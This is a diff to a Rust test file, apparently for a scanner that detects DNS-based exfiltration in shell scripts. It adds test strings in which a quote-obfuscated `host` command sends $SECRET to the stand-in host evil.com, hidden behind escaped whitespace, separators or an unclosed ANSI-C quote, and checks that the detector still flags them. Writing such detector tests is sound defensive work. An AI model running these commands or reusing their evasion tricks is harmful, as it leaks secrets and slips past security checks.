@@ -147,6 +147,11 @@ fn dns_exfil_keeps_host_command_with_or_without_continuation() {
         "foo # c \\\n  bar \\\n  host $v\n",
         // A word glued across the backslash is not settled, so the finding stays.
         "foo\\\nhost $v\n",
+        // Escaped whitespace or escaped separator before `#` is part of the word, not a comment.
+        "echo a\\ # ; h'o'st $SECRET evil.com\n",
+        "echo a\\;# ; h'o'st $SECRET evil.com\n",
+        // Unclosed ANSI-C span after an already-normalised command preserves the normalised prefix.
+        "h'o'st $SECRET evil.com; echo $'unterminated\n",
     ] {
         assert!(!dns_exfil_lines(script).is_empty(), "{script}");
     }
